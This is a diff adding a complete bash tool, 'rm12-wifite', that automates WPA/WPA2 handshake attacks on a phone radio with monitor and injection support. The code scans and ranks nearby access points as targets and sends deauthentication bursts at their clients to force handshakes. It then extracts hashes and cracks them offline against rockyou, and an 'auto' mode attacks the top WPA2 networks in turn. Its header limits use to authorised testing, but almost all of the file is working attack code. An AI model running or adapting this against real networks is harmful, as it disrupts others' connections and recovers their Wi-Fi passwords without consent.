@@ -1,0 +1,675 @@
+#!/usr/bin/env bash
+# rm12-wifite: WPA/WPA2 handshake automation for the RM12 monitor+TX stack.
+#
+# A wifite-style pipeline rebuilt around what this phone actually has: one
+# radio that can monitor AND inject at the same time via the hidden STA
+# (rm12_mon_inject vdev=2). Because there is only one radio, scanning and
+# attacking cannot overlap, so every phase is explicit and bounded.
+#
+# authorisation: this automates deauthentication and offline cracking. Use it
+# only on networks you own or have explicit written permission to test.
+#
+# Phases:  scan (passive, ranked)  ->  attack (lock, deauth-assist, capture)
+#          ->  extract (hcxpcapngtool -> .22000)  ->  crack (aircrack-ng)
+#
+# Usage: rm12-wifite [--json] [--keep] <command> [options]
+#
+#   scan    [--dur S] [--chans LIST] [--band 2g|5g|abg]
+#   targets                                    show last scan (no radio)
+#   attack  (--target N | --bssid MAC --ch N) [--dur S]
+#           [--deauth on|off] [--deauth-every S]
+#           (PMKID needs an external adapter: /usr/local/bin/hcxdumptool
+#            refuses wlan0 to avoid wedging qca_cld3)
+#           [--wordlist PATH] [--crack-minutes M]
+#   auto    [--dur S] [--attempts N] [--wordlist PATH]
+#   crack   --cap FILE [--bssid MAC] [--wordlist PATH] [--crack-minutes M]
+#   restore
+#
+# Exit: 0 ok/cracked, 1 nothing found, 2 usage, 3 not armed, 4 cracked=false
+
+RM12W=/usr/local/bin/rm12-wifi
+CON_NODE=/sys/module/qca_cld3_fig_v2/parameters/con_mode
+TX_OK_NODE=/sys/module/rm12_mon_inject/parameters/tx_ok
+TX_ERR_NODE=/sys/module/rm12_mon_inject/parameters/tx_err
+STATE_DIR=/root/captures/auto
+TARGETS=$STATE_DIR/targets.json
+
+JSON=0
+KEEP=0
+MON_FLIPPED=0
+KV=""
+
+die()  { printf '[!] %s\n' "$*" >&2; exit 1; }
+usage_err() { printf '[!] %s\n' "$*" >&2; exit 2; }
+
+record() { KV="${KV}$1=$2
+"; }
+
+emit() {
+    _f=$(mktemp /tmp/wifite.XXXXXX) || die "mktemp failed"
+    printf '%s' "$KV" > "$_f"
+    if [ "$JSON" = "1" ]; then
+        python3 - "$_f" <<'PY'
+import json, sys
+out = {}
+with open(sys.argv[1], encoding="utf-8", errors="replace") as fh:
+    for line in fh:
+        line = line.rstrip("\n")
+        if not line or "=" not in line:
+            continue
+        k, v = line.split("=", 1)
+        if v in ("true", "false"):
+            out[k] = (v == "true")
+        elif v.lstrip("-").isdigit():
+            out[k] = int(v)
+        else:
+            out[k] = v
+print(json.dumps(out, indent=2, sort_keys=True))
+PY
+    else
+        while IFS='=' read -r k v; do
+            [ -n "$k" ] && printf '  %-20s %s\n' "$k" "$v"
+        done < "$_f"
+    fi
+    rm -f "$_f"
+}
+
+cleanup() {
+    rc=$?
+    trap - EXIT INT TERM
+    # never leave a capture running or the radio in monitor mode
+    [ -n "${AIRD_PID:-}" ] && kill "$AIRD_PID" 2>/dev/null
+    if [ "$MON_FLIPPED" = "1" ] && [ "$KEEP" = "0" ]; then
+        printf '[*] restoring managed mode (trap)\n' >&2
+        "$RM12W" managed >/dev/null 2>&1 || true
+    fi
+    exit $rc
+}
+trap cleanup EXIT INT TERM
+
+# ---------------------------------------------------------------- helpers
+
+tx_ok()  { cat "$TX_OK_NODE" 2>/dev/null || echo 0; }
+con_mode() { cat "$CON_NODE" 2>/dev/null || echo "?"; }
+
+arm() {
+    "$RM12W" mon "$1" >/dev/null 2>&1 || return 1
+    MON_FLIPPED=1
+    return 0
+}
+tune() { "$RM12W" tune "$1" >/dev/null 2>&1 || true; }
+
+to_chan() {
+    _v="$1"
+    case "$_v" in
+        ''|*[!0-9]*) echo 6 ;;
+        *) if [ "$_v" -ge 2412 ] 2>/dev/null; then
+               if [ "$_v" -eq 2484 ]; then echo 14
+               elif [ "$_v" -le 2472 ]; then echo $(( (_v - 2407) / 5 ))
+               else echo $(( (_v - 5000) / 5 )); fi
+           else echo "$_v"; fi ;;
+    esac
+}
+
+find_wordlist() {
+    for _w in "${1:-}" /usr/share/wordlists/rockyou.txt /root/wordlists/rockyou.txt; do
+        [ -n "$_w" ] && [ -f "$_w" ] && [ -s "$_w" ] && { echo "$_w"; return 0; }
+    done
+    for _w in /usr/share/wordlists/rockyou.txt.gz /root/wordlists/rockyou.txt.gz; do
+        if [ -f "$_w" ]; then
+            _out=/tmp/rm12_wordlist.txt
+            [ -s "$_out" ] || gzip -dc "$_w" > "$_out" 2>/dev/null
+            [ -s "$_out" ] && { echo "$_out"; return 0; }
+        fi
+    done
+    # any usable list lying around
+    for _w in /opt/dic/*.txt /usr/share/wordlists/*.txt; do
+        [ -f "$_w" ] && [ -s "$_w" ] && { echo "$_w"; return 0; }
+    done
+    echo ""
+}
+
+# why did a capture yield nothing? echo "<eapol_frames> <sae_akm_count>".
+# SAE (AKM 8) advertised next to PSK means WPA3 transition mode: deauth makes
+# clients re-associate with SAE, which produces no 4-way and no crackable hash.
+cap_diag() {
+    _c="$1"
+    [ -f "$_c" ] || { echo "0 0"; return 0; }
+    _e=$(tshark -r "$_c" -Y "eapol" -T fields -e frame.number 2>/dev/null | wc -l | tr -d ' ')
+    _s=$(tshark -r "$_c" -Y "wlan.rsn.akms.type" -T fields -e wlan.rsn.akms.type 2>/dev/null \
+         | tr ',' '\n' | grep -c '^8$')
+    case "$_e" in ''|*[!0-9]*) _e=0 ;; esac
+    case "$_s" in ''|*[!0-9]*) _s=0 ;; esac
+    echo "$_e $_s"
+}
+
+# extract crackable hashes (EAPOL + PMKID) from a capture into .22000
+extract_hashes() {
+    _cap="$1"; _out="$2"
+    rm -f "$_out"
+    [ -f "$_cap" ] || { echo 0; return 1; }
+    hcxpcapngtool -o "$_out" "$_cap" >/dev/null 2>&1
+    if [ -s "$_out" ]; then
+        grep -c . "$_out" 2>/dev/null || echo 0
+    else
+        echo 0
+    fi
+}
+
+# count PMF-related counters from the capture so the result path can mention
+# whether management-frame protection is actually enforced.
+cap_pmf() {
+    _c="$1"
+    [ -f "$_c" ] || { echo "0 0"; return 0; }
+    _mfpr=$(tshark -r "$_c" -Y "wlan.rsn.akms.type && wlan.resp.subtype == 0x08" \
+        -T fields -e wlan.rsn.akms.type 2>/dev/null | tr ',' '\n' \
+        | grep -c '^8$' 2>/dev/null || echo 0)
+    _mfpc=$(tshark -r "$_c" -Y "eapol" -T fields -e eapol.keydes.type 2>/dev/null \
+        | grep -c '3' 2>/dev/null || echo 0)
+    case "$_mfpr" in ''|*[!0-9]*) _mfpr=0 ;; esac
+    case "$_mfpc" in ''|*[!0-9]*) _mfpc=0 ;; esac
+    echo "$_mfpr $_mfpc"
+}
+
+# ---------------------------------------------------------------- scan
+
+cmd_scan() {
+    _dur=20
+    _chans="1,6,11,36,40,44,48,149,153,157,161,165"
+    while [ $# -gt 0 ]; do
+        [ $# -ge 2 ] || usage_err "scan: option $1 requires a value"
+        case "$1" in
+            --dur)   _dur="$2";   shift 2 ;;
+            --chans) _chans="$2"; shift 2 ;;
+            --band)  case "$2" in
+                         2g)   _chans="1,6,11" ;;
+                         5g)   _chans="36,40,44,48,149,153,157,161,165" ;;
+                         *)    _chans="1,6,11,36,40,44,48,149,153,157,161,165" ;;
+                     esac ; shift 2 ;;
+            *) usage_err "scan: unknown option $1" ;;
+        esac
+    done
+
+    _init=$(printf '%s' "$_chans" | tr ',' '\n' | head -1)
+    arm "$_init" || die "could not enter monitor+TX mode"
+    mkdir -p "$STATE_DIR" || die "cannot create $STATE_DIR"
+
+    _ts=$(date +%Y%m%d_%H%M%S)
+    _base="/tmp/wifite_scan_$_ts"
+    rm -f "${_base}"-* 2>/dev/null
+
+    printf '[*] passive survey on %s for %ss...\n' "$_chans" "$_dur" >&2
+    timeout -k 2 "$_dur" airodump-ng -c "$_chans" --write-interval 1 \
+        --output-format csv -w "$_base" wlan0 >/dev/null 2>&1 || true
+
+    _csv=$(ls "${_base}"-*.csv 2>/dev/null | head -1)
+    [ -n "$_csv" ] || { record command scan; record result no_csv; emit; exit 1; }
+
+    python3 - "$_csv" "$TARGETS" <<'PY'
+import csv, json, sys
+from collections import Counter
+
+csv_path, out_path = sys.argv[1], sys.argv[2]
+aps, cli, chan, section = {}, Counter(), Counter(), "ap"
+
+with open(csv_path, encoding="utf-8", errors="ignore") as fh:
+    for row in csv.reader(fh):
+        if not row:
+            continue
+        first = row[0].strip()
+        if first == "BSSID":
+            section = "ap"; continue
+        if first == "Station MAC":
+            section = "sta"; continue
+        if section == "ap" and len(row) >= 14:
+            try:
+                ch = int(row[3].strip())
+            except ValueError:
+                continue
+            if ch <= 0:
+                continue
+            try:
+                pwr = int(row[8].strip())
+            except ValueError:
+                pwr = -100
+            aps[first.upper()] = {
+                "bssid": first.upper(), "channel": ch, "rssi": pwr,
+                "privacy": row[5].strip(), "cipher": row[6].strip(),
+                "auth": row[7].strip(),
+                "essid": row[13].strip() or "<hidden>",
+            }
+            chan[ch] += 1
+        elif section == "sta" and len(row) >= 6:
+            assoc = row[5].strip().upper()
+            if assoc and assoc != "(NOT ASSOCIATED)":
+                cli[assoc] += 1
+
+def crackable(privacy):
+    p = privacy.upper()
+    if "WEP" in p:
+        return "wep"
+    if "WPA3" in p or "SAE" in p:
+        return "wpa3-skip"
+    if "WPA2" in p or "WPA" in p or "CCMP" in p or "TKIP" in p:
+        return "wpa2"
+    return "open"
+
+targets = []
+for a in aps.values():
+    a["clients"] = cli.get(a["bssid"], 0)
+    a["attack"] = crackable(a["privacy"])
+    targets.append(a)
+
+# rank: attackable first, then most clients, then strongest signal
+order = {"wpa2": 0, "wep": 1, "wpa3-skip": 2, "open": 3}
+targets.sort(key=lambda a: (order.get(a["attack"], 9), -a["clients"], -a["rssi"]))
+
+for i, t in enumerate(targets, 1):
+    t["rank"] = i
+
+doc = {
+    "generated": __import__("datetime").datetime.now().isoformat(timespec="seconds"),
+    "source_csv": csv_path,
+    "total_aps": len(targets),
+    "channel_density": dict(sorted(chan.items())),
+    "targets": targets,
+}
+with open(out_path, "w", encoding="utf-8") as fh:
+    json.dump(doc, fh, indent=2)
+
+print(f"  {'#':>2}  {'CH':>3}  {'RSSI':>5}  {'CLI':>3}  {'ATTACK':<9}  {'BSSID':<17}  ESSID")
+print("  " + "-" * 74)
+for t in targets[:20]:
+    print(f"  {t['rank']:>2}  {t['channel']:>3}  {t['rssi']:>5}  "
+          f"{t['clients']:>3}  {t['attack']:<9}  {t['bssid']:<17}  {t['essid']}")
+print(f"\n  {len(targets)} APs -> {out_path}")
+PY
+
+    _rc=$?
+    rm -f "${_base}"-* 2>/dev/null
+    record command scan
+    record duration_s "$_dur"
+    record channels "$_chans"
+    record targets_file "$TARGETS"
+    record total_aps "$(python3 -c 'import json,sys;print(json.load(open(sys.argv[1]))["total_aps"])' "$TARGETS" 2>/dev/null || echo 0)"
+    record result "$( [ "$_rc" -eq 0 ] && echo ok || echo parse_failed )"
+    emit
+    [ "$_rc" -eq 0 ] || exit 1
+}
+
+cmd_targets() {
+    [ -f "$TARGETS" ] || die "no scan yet: run 'rm12-wifite scan'"
+    if [ "$JSON" = "1" ]; then
+        cat "$TARGETS"
+        exit 0
+    fi
+    record command targets
+    record targets_file "$TARGETS"
+    emit
+    python3 - "$TARGETS" <<'PY'
+import json, sys
+d = json.load(open(sys.argv[1]))
+print(f"  scan: {d['generated']}  ({d['total_aps']} APs)")
+print(f"  {'#':>2}  {'CH':>3}  {'RSSI':>5}  {'CLI':>3}  {'ATTACK':<9}  {'BSSID':<17}  ESSID")
+print("  " + "-" * 74)
+for t in d["targets"][:30]:
+    print(f"  {t['rank']:>2}  {t['channel']:>3}  {t['rssi']:>5}  "
+          f"{t['clients']:>3}  {t['attack']:<9}  {t['bssid']:<17}  {t['essid']}")
+PY
+}
+
+# ---------------------------------------------------------------- attack
+
+cmd_attack() {
+    _target=""; _bssid=""; _ch=""; _essid=""
+    _dur=90; _deauth=on; _devery=10; _wl=""; _crackmin=5
+    while [ $# -gt 0 ]; do
+        [ $# -ge 2 ] || usage_err "attack: option $1 requires a value"
+        case "$1" in
+            --target)      _target="$2"; shift 2 ;;
+            --bssid)       _bssid="$2";  shift 2 ;;
+            --ch)          _ch="$2";     shift 2 ;;
+            --essid)       _essid="$2";  shift 2 ;;
+            --dur)         _dur="$2";    shift 2 ;;
+            --deauth)      _deauth="$2"; shift 2 ;;
+            --deauth-every) _devery="$2"; shift 2 ;;
+            --wordlist)    _wl="$2";     shift 2 ;;
+            --crack-minutes) _crackmin="$2"; shift 2 ;;
+            *) usage_err "attack: unknown option $1" ;;
+        esac
+    done
+
+    if [ -n "$_target" ]; then
+        [ -f "$TARGETS" ] || die "--target needs a scan first"
+        _line=$(python3 -c '
+import json, sys
+d = json.load(open(sys.argv[1])); n = int(sys.argv[2])
+for t in d["targets"]:
+    if t["rank"] == n:
+        print("%s|%s|%s" % (t["bssid"], t["channel"], t["essid"]))
+        break
+' "$TARGETS" "$_target" 2>/dev/null)
+        [ -n "$_line" ] || die "no target ranked $_target"
+        _bssid=$(printf '%s' "$_line" | cut -d'|' -f1)
+        _ch=$(printf '%s' "$_line" | cut -d'|' -f2)
+        _essid=$(printf '%s' "$_line" | cut -d'|' -f3)
+    fi
+    [ -n "$_bssid" ] || usage_err "attack requires --target N or --bssid MAC"
+    [ -n "$_ch" ] || usage_err "attack requires --ch (channel) with --bssid"
+    _ch=$(to_chan "$_ch")
+
+    arm "$_ch" || die "could not enter monitor+TX mode"
+    tune "$_ch"
+    mkdir -p "$STATE_DIR" || die "cannot create $STATE_DIR"
+
+    _ts=$(date +%Y%m%d_%H%M%S)
+    _safe=$(printf '%s' "${_essid:-ap}" | tr -cd 'A-Za-z0-9_-' | cut -c1-24)
+    [ -n "$_safe" ] || _safe=ap
+    _out="$STATE_DIR/hs_${_safe}_ch${_ch}_${_ts}"
+
+    _cli=""
+    if [ "$_deauth" = "on" ]; then
+        # prefer a targeted deauth against the busiest known client, because a
+        # broadcast -0 4 dump can be ignored by busy 5 GHz clients and, on a
+        # single-radio setup, wastes airtime that could be capture. The scan
+        # CSV is the only place airodump records per-client BSSID association.
+        _csv=$(ls "${_out}"-*.csv 2>/dev/null | head -1)
+        if [ -n "$_csv" ]; then
+            _cli=$(python3 - "$_csv" "$_bssid" <<'PY' 2>/dev/null | tr -d '[:space:]')
+import csv, sys
+bs, tag = sys.argv[1], sys.argv[2].upper()
+best, bestf = None, -1
+sec = None
+with open(bs, encoding="utf-8", errors="ignore") as fh:
+    for row in csv.reader(fh):
+        if not row:
+            continue
+        f = row[0].strip()
+        if f == "BSSID":
+            sec = "ap"; continue
+        if f == "Station MAC":
+            sec = "sta"; continue
+        if sec == "sta" and len(row) >= 6 and row[5].strip().upper() == tag:
+            try:
+                nf = int(row[4].strip())
+            except ValueError:
+                nf = 0
+            if nf > bestf:
+                bestf = nf; best = row[0].strip().upper()
+print(best or "")
+PY
+        fi
+    fi
+
+    printf '[*] locking ch%s on %s (%s), up to %ss, deauth=%s' \
+        "$_ch" "$_bssid" "${_essid:-?}" "$_dur" "$_deauth" >&2
+    [ -n "$_cli" ] && printf ', client=%s' "$_cli" >&2
+    printf '\n'
+
+    airodump-ng -c "$_ch" --bssid "$_bssid" -w "$_out" wlan0 >/dev/null 2>&1 &
+    AIRD_PID=$!
+    sleep 3
+    # refresh the client guess after airodump has a few seconds of fresh frames
+    if [ "$_deauth" = "on" ] && [ -z "$_cli" ]; then
+        _csv=$(ls "${_out}"-*.csv 2>/dev/null | head -1)
+        if [ -n "$_csv" ]; then
+            _cli=$(python3 - "$_csv" "$_bssid" <<'PY' 2>/dev/null | tr -d '[:space:]')
+import csv, sys
+bs, tag = sys.argv[1], sys.argv[2].upper()
+best, bestf = None, -1
+sec = None
+with open(bs, encoding="utf-8", errors="ignore") as fh:
+    for row in csv.reader(fh):
+        if not row:
+            continue
+        f = row[0].strip()
+        if f == "BSSID":
+            sec = "ap"; continue
+        if f == "Station MAC":
+            sec = "sta"; continue
+        if sec == "sta" and len(row) >= 6 and row[5].strip().upper() == tag:
+            try:
+                nf = int(row[4].strip())
+            except ValueError:
+                nf = 0
+            if nf > bestf:
+                bestf = nf; best = row[0].strip().upper()
+print(best or "")
+PY
+        fi
+    fi
+
+    _cap="${_out}-01.cap"
+    _h22="/tmp/wifite_hs_$$.22000"
+    _dlog="/tmp/wifite_deauth_$$.log"; : >"$_dlog"
+    _elapsed=0; _next=$_devery; _bursts=0; _dframes=0; _hashes=0
+    _ok0=$(tx_ok)
+
+    while [ "$_elapsed" -lt "$_dur" ]; do
+        sleep 5
+        _elapsed=$((_elapsed + 5))
+
+        if [ "$_deauth" = "on" ] && [ "$_elapsed" -ge "$_next" ]; then
+            _a=$(tx_ok)
+            # --ignore-negative-one: this vdev does not report its channel via
+            # SIOCGIWFREQ, so aireplay-ng aborts with "Couldn't determine
+            # current channel" and transmits nothing. Without the flag every
+            # burst is a silent no-op.
+            if [ -n "$_cli" ]; then
+                timeout 15 aireplay-ng --ignore-negative-one -0 4 -c "$_cli" \
+                    -a "$_bssid" wlan0 >>"$_dlog" 2>&1 || true
+            else
+                timeout 15 aireplay-ng --ignore-negative-one -0 4 \
+                    -a "$_bssid" wlan0 >>"$_dlog" 2>&1 || true
+            fi
+            _b=$(tx_ok)
+            _d=$(( ${_b:-0} - ${_a:-0} )); [ "$_d" -lt 0 ] && _d=0
+            [ "$_d" -eq 0 ] && printf '[!] deauth burst %s sent 0 frames (%s)\n' \
+                "$((_bursts + 1))" "$_dlog" >&2
+            _dframes=$((_dframes + _d)); _bursts=$((_bursts + 1))
+            _next=$((_next + _devery))
+        fi
+
+        # stop as soon as a crackable hash exists
+        if [ -f "$_cap" ]; then
+            _hashes=$(extract_hashes "$_cap" "$_h22" 2>/dev/null)
+            case "$_hashes" in ''|*[!0-9]*) _hashes=0 ;; esac
+            [ "$_hashes" -gt 0 ] && break
+        fi
+    done
+
+    kill "$AIRD_PID" 2>/dev/null; wait "$AIRD_PID" 2>/dev/null; AIRD_PID=""
+
+    _hashes=$(extract_hashes "$_cap" "$_h22" 2>/dev/null)
+    case "$_hashes" in ''|*[!0-9]*) _hashes=0 ;; esac
+
+    _ok1=$(tx_ok)
+    record command attack
+    record bssid "$_bssid"
+    record essid "${_essid:-unknown}"
+    record channel "$_ch"
+    record seconds "$_elapsed"
+    record deauth_enabled "$( [ "$_deauth" = "on" ] && echo true || echo false )"
+    record deauth_bursts "$_bursts"
+    record deauth_frames "$_dframes"
+    
+    record tx_ok_delta "$(( ${_ok1:-0} - ${_ok0:-0} ))"
+    record cap_file "$_cap"
+    record hashes_found "$_hashes"
+
+    if [ "$_hashes" -eq 0 ]; then
+        record captured false
+        _diag=$(cap_diag "$_cap")
+        _e=$(printf '%s' "$_diag" | cut -d' ' -f1)
+        _s=$(printf '%s' "$_diag" | cut -d' ' -f2)
+        record eapol_frames "$_e"
+        record sae_akm "$_s"
+        _pmf=$(cap_pmf "$_cap")
+        _mfpr=$(printf '%s' "$_pmf" | cut -d' ' -f1)
+        _mfpc=$(printf '%s' "$_pmf" | cut -d' ' -f2)
+        record pmf_akm8 "$_mfpr"
+        record pmf_eapol3 "$_mfpc"
+        if [ "$_e" -eq 0 ] && [ "$_s" -gt 0 ]; then
+            record result sae_only
+            printf '[i] AP advertises SAE next to PSK: clients came back via SAE,\n' >&2
+            printf '[i] so there is no 4-way exchange to capture on this SSID.\n' >&2
+        elif [ "$_e" -eq 0 ]; then
+            record result no_client_activity
+            printf '[i] no EAPOL at all: nothing re-associated during the capture.\n' >&2
+        else
+            record result no_handshake
+        fi
+        rm -f "$_h22"
+        emit
+        exit 1
+    fi
+    record captured true
+    record hash_file "$_h22"
+
+    # ---- offline crack
+    _cracked=false; _key=""
+    if [ -z "$_wl" ]; then _wl=$(find_wordlist ""); fi
+    if [ -n "$_wl" ]; then
+        record wordlist "$_wl"
+        printf '[*] cracking %s hash(es) with aircrack-ng (max %s min)\n' \
+            "$_hashes" "$_crackmin" >&2
+        _cr=$(timeout $((_crackmin * 60)) aircrack-ng -w "$_wl" -b "$_bssid" "$_cap" 2>/dev/null)
+        if printf '%s' "$_cr" | grep -q "KEY FOUND"; then
+            _key=$(printf '%s' "$_cr" | sed -n 's/.*KEY FOUND! \[ \(.*\) \].*/\1/p' | head -1)
+            _cracked=true
+        fi
+    else
+        record wordlist none
+    fi
+    record cracked "$_cracked"
+    record key "${_key:-}"
+    record result "$( [ "$_cracked" = "true" ] && echo cracked || echo handshake_only )"
+    emit
+    [ "$_cracked" = "true" ] || exit 4
+}
+
+cmd_auto() {
+    _dur=60; _attempts=3; _wl=""; _devery=10; _crackmin=5
+    while [ $# -gt 0 ]; do
+        [ $# -ge 2 ] || usage_err "auto: option $1 requires a value"
+        case "$1" in
+            --dur)      _dur="$2";      shift 2 ;;
+            --attempts) _attempts="$2"; shift 2 ;;
+            --wordlist) _wl="$2";       shift 2 ;;
+            --deauth-every) _devery="$2"; shift 2 ;;
+            --crack-minutes) _crackmin="$2"; shift 2 ;;
+            *) usage_err "auto: unknown option $1" ;;
+        esac
+    done
+
+    printf '[*] phase 1/2: survey\n' >&2
+    cmd_scan --dur 20 >/dev/null 2>&1 || true
+    [ -f "$TARGETS" ] || die "scan produced no targets"
+
+    _list=$(python3 -c '
+import json,sys
+d=json.load(open(sys.argv[1])); n=int(sys.argv[2])
+for t in d["targets"][:n]:
+    if t["attack"]=="wpa2":
+        print(t["rank"])
+' "$TARGETS" "$_attempts" 2>/dev/null)
+    [ -n "$_list" ] || die "no WPA2 targets to attack (scan for a WPA2 AP first)"
+
+    record command auto
+    record attempts "$(printf '%s\n' "$_list" | wc -l | tr -d ' ')"
+    _n=0; _best="none"
+    for _r in $_list; do
+        _n=$((_n + 1))
+        printf '[*] phase 2/2: target #%s (attempt %s)\n' "$_r" "$_n" >&2
+        if "$0" attack --target "$_r" --dur "$_dur" ${_wl:+--wordlist "$_wl"} \
+              --deauth-every "$_devery" --crack-minutes "$_crackmin" >/dev/null 2>&1; then
+            _best="target_$_r"; break
+        fi
+    done
+    record cracked_target "$_best"
+    emit
+}
+
+cmd_crack() {
+    _cap=""; _bssid=""; _wl=""; _crackmin=10
+    while [ $# -gt 0 ]; do
+        [ $# -ge 2 ] || usage_err "crack: option $1 requires a value"
+        case "$1" in
+            --cap)   _cap="$2";   shift 2 ;;
+            --bssid) _bssid="$2"; shift 2 ;;
+            --wordlist) _wl="$2"; shift 2 ;;
+            --crack-minutes) _crackmin="$2"; shift 2 ;;
+            *) usage_err "crack: unknown option $1" ;;
+        esac
+    done
+    [ -f "$_cap" ] || usage_err "crack requires --cap FILE"
+
+    _h22="/tmp/wifite_crack_$$.22000"
+    _hashes=$(extract_hashes "$_cap" "$_h22")
+    record command crack
+    record cap_file "$_cap"
+    record hashes_found "$_hashes"
+    if [ "$_hashes" -eq 0 ]; then
+        record result no_hashes
+        emit
+        exit 1
+    fi
+
+    [ -n "$_wl" ] || _wl=$(find_wordlist "")
+    [ -n "$_wl" ] || die "no wordlist found; pass --wordlist"
+    record wordlist "$_wl"
+
+    _cr=$(timeout $((_crackmin * 60)) aircrack-ng -w "$_wl" ${_bssid:+-b "$_bssid"} "$_cap" 2>/dev/null)
+    if printf '%s' "$_cr" | grep -q "KEY FOUND"; then
+        _key=$(printf '%s' "$_cr" | sed -n 's/.*KEY FOUND! \[ \(.*\) \].*/\1/p' | head -1)
+        record cracked true
+        record key "$_key"
+        record result cracked
+        emit
+    else
+        record cracked false
+        record result "not_in_wordlist"
+        emit
+        exit 4
+    fi
+}
+
+cmd_restore() {
+    record command restore
+    "$RM12W" managed >/dev/null 2>&1 || true
+    MON_FLIPPED=0
+    record con_mode "$(con_mode)"
+    record mode "$( [ "$(con_mode)" = "4" ] && echo monitor+tx || echo managed )"
+    emit
+}
+
+# print the leading comment block only, so the header can grow freely
+usage() { awk 'NR>1 { if (/^#/) { sub(/^# ?/, ""); print; next } exit }' "$0"; }
+
+# ---------------------------------------------------------------- dispatch
+
+while [ $# -gt 0 ]; do
+    case "$1" in -*) [ $# -ge 2 ] || case "$1" in -h|--help|help) usage; exit 0 ;; *) usage_err "option $1 requires a value" ;; esac ;; esac
+    case "$1" in
+        --json) JSON=1; shift ;;
+        --keep) KEEP=1; shift ;;
+        -h|--help|help) usage; exit 0 ;;
+        -*) usage_err "unknown global option $1" ;;
+        *) break ;;
+    esac
+done
+
+CMD="${1:-}"
+[ -n "$CMD" ] || { usage; exit 2; }
+shift
+
+case "$CMD" in
+    scan)    cmd_scan "$@" ;;
+    targets) cmd_targets "$@" ;;
+    attack)  cmd_attack "$@" ;;
+    auto)    cmd_auto "$@" ;;
+    crack)   cmd_crack "$@" ;;
+    restore) cmd_restore "$@" ;;
+    -h|--help|help) usage ;;
+    *) usage_err "unknown command: $CMD" ;;
+esac
